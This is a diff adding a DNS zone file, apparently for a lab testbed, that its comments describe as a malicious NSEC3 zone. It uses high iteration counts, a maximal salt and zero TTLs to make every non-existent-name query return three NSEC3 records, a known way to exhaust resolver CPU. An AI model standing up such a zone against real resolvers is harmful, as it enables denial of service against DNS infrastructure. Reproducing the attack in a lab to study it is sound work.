@@ -1,0 +1,24 @@
+; attack.er — Malicious NSEC3 Attack Zone
+; NSEC3 Parameters: iterations=150, salt=255 bytes
+; Zone is intentionally structured to always return
+; exactly 3 NSEC3 records per non-existent query.
+
+$ORIGIN attack.er.
+$TTL 0
+
+; SOA Record
+@   IN  SOA ns1.attack.er. admin.attack.er. (
+            2024031001  ; Serial
+            3600        ; Refresh
+            900         ; Retry
+            604800      ; Expire
+            0           ; Minimum TTL
+        )
+
+; Nameserver Records
+@       IN  NS  ns1.attack.er.
+ns1     IN  A   172.20.0.4
+
+; These are the only two real hostnames.
+; The zone is constructed so queries for ANY
+; non-existent subdomain trigger all 3 NSEC3 records.
